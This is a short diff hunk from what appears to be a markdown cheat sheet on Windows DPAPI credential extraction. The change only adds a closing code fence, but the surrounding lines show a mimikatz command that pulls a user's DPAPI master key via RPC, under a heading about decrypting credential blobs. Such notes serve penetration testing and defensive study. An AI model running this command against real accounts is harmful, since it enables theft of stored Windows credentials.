@@ -54,6 +54,8 @@ mimikatz dpapi::masterkey /in:"C:\Users\<username>\AppData\Roaming\Microsoft\Pro
 
 ```
 mimikatz dpapi::masterkey /in:"C:\Users\<username>\AppData\Roaming\Microsoft\Protect\<SID>\<GUID>" /rpc
+```
+
 
 # Decrypt credential blob
 
